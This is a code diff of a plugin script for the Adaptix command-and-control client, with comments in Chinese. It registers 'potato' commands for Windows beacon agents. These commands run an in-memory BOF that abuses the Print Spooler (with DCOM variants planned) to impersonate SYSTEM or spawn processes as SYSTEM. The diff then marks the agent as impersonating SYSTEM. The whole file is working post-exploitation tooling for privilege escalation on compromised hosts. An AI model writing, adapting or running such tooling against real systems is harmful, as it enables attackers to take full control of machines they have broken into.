@@ -1,6 +1,15 @@
-# Adaptix 插件入口：把 potato-kit 的 BOF 注册成客户端命令
-# 放置：与 bin/ 同级（ax.script_dir() 指向本文件所在目录）
-# 载入：客户端 → 主菜单 AxScript → Script manager → Load new → 选本文件
+// ============================================================================
+// potato-kit —— Adaptix 插件入口（axs）
+// 放置：与 bin/ 同级（ax.script_dir() 指向本文件所在目录）
+// 载入：客户端 → 主菜单 AxScript → Script manager → Load new → 选本文件
+//
+// 本 fork 的客户端 API 约定（已按 AdaptixClient/Headers/Client/AxScript 核对）：
+//   ax.create_command(name, description, example, message)  -> 命令对象
+//   ax.create_commands_group(name, [commands...])           -> 命令组对象
+//   ax.register_commands_group(group, agents, os, listeners)
+//   command.setPreHook(function (agentId, cmdline, parsed_json, ...args) {})
+//   ax.execute_alias(agentId, cmdline, "execute bof ...", "Task: ...", hook?)
+// ============================================================================
 
 var metadata = {
     name: "potato-kit",
@@ -8,33 +17,37 @@ var metadata = {
 };
 
 // ---------- 公共：定位 bin/ 目录（script_dir() 一般已带结尾 /，这里再兜一层）----------
-function kitDir() {
-    let d = ax.script_dir();
+var kitDir = function () {
+    var d = ax.script_dir();
     if (d.length && d[d.length - 1] !== "/" && d[d.length - 1] !== "\\")
         d = d + "/";
     return d;
-}
+};
 
 // ---------- 公共：跑 potato_tail.<arch>.o ----------
-function runTail(id, cmdline, mode, cmd, taskName, hook) {
-    let bof = kitDir() + "bin/potato_tail." + ax.arch(id) + ".o";
-    let p   = ax.bof_pack("int,wstr", [mode, cmd]);
+// mode 与 bof/potato_tail.c 对应：0 自检 / 1 Spooler / 2 变体触发 / 3 等外部触发
+var runTail = function (id, cmdline, mode, cmd, taskName, hook) {
+    var bof = kitDir() + "bin/potato_tail." + ax.arch(id) + ".o";
+    var p   = ax.bof_pack("int,wstr", [mode, cmd]);
+    var line = 'execute bof "' + bof + '" ' + p;
     if (hook)
-        ax.execute_alias(id, cmdline, `execute bof "${bof}" ${p}`, taskName, hook);
+        ax.execute_alias(id, cmdline, line, taskName, hook);
     else
-        ax.execute_alias(id, cmdline, `execute bof "${bof}" ${p}`, taskName);
-}
+        ax.execute_alias(id, cmdline, line, taskName);
+};
 
 // mode 0：尾段自检（同用户），确认 BOF 通道与本机管道/令牌路径可用
-var _c_selftest = ax.create_command("selftest", "Verify the BOF tail (pipe + token) works", "potato selftest");
-_c_selftest.setPreHook(function (id, cmdline, parsed_json, ...parsed_lines) {
+var _c_selftest = ax.create_command("selftest", "Verify the BOF tail (pipe + token) works",
+                                    "potato selftest");
+_c_selftest.setPreHook(function (id, cmdline, parsed_json) {
     runTail(id, cmdline, 0, "", "Task: potato selftest (BOF)");
 });
 
-// mode 1 + 无 cmd：spooler 触发后直接把 SYSTEM 令牌塞进当前会话（不落地）
-var _c_token = ax.create_command("token", "Impersonate SYSTEM via Spooler (no process)", "potato token");
-_c_token.setPreHook(function (id, cmdline, parsed_json, ...parsed_lines) {
-    let hook = function (task) {
+// mode 1 且无 cmd：spooler 触发后把 SYSTEM 令牌塞进当前会话（不落地）
+var _c_token = ax.create_command("token", "Impersonate SYSTEM via Spooler (no new process)",
+                                 "potato token");
+_c_token.setPreHook(function (id, cmdline, parsed_json) {
+    var hook = function (task) {
         if (/BeaconUseToken -> SYSTEM/.test(task.text))
             ax.agent_set_impersonate(task.agent, "SYSTEM", true);
         return task;
@@ -42,22 +55,23 @@ _c_token.setPreHook(function (id, cmdline, parsed_json, ...parsed_lines) {
     runTail(id, cmdline, 1, "", "Task: potato token (BOF, spooler)", hook);
 });
 
-// mode 1 + cmd：spooler 触发后以 SYSTEM 起进程
-var _c_run = ax.create_command("run", "Spawn a process as SYSTEM via Spooler",
+// mode 1 且带 cmd：spooler 触发后以 impersonate 后的身份起进程
+var _c_run = ax.create_command("run", "Spawn a process via Spooler",
                                "potato run C:\\Windows\\System32\\cmd.exe /c whoami");
 _c_run.addArgString("cmd", true);
-_c_run.setPreHook(function (id, cmdline, parsed_json, ...parsed_lines) {
+_c_run.setPreHook(function (id, cmdline, parsed_json) {
     runTail(id, cmdline, 1, parsed_json["cmd"], "Task: potato spawn (BOF, spooler)");
 });
 
-// mode 2：变体触发端（DCOM/RpcSs/EFS…）——移植后在这里挂参数
-var _c_dcom = ax.create_command("dcom", "DCOM-based potato (needs bin/potato_tail mode 2 ported)",
-                                "potato dcom token");
-_c_dcom.setPreHook(function (id, cmdline, parsed_json, ...parsed_lines) {
+// mode 2：变体触发端（DCOM/RpcSs/EFS…），移植进 potato_tail.c 后再用
+var _c_dcom = ax.create_command("dcom", "DCOM-based potato (needs mode 2 ported in potato_tail.c)",
+                               "potato dcom");
+_c_dcom.setPreHook(function (id, cmdline, parsed_json) {
     runTail(id, cmdline, 2, "", "Task: potato DCOM (BOF)");
 });
 
 var cmd_potato = ax.create_command("potato", "SeImpersonate potato family (memory-only BOF)");
 cmd_potato.addSubCommands([_c_selftest, _c_token, _c_run, _c_dcom]);
 
-ax.register_commands_group("potato-kit", [cmd_potato], ["beacon"], ["windows"]);
+var group_potato = ax.create_commands_group("potato-kit", [cmd_potato]);
+ax.register_commands_group(group_potato, ["beacon"], ["windows"], []);
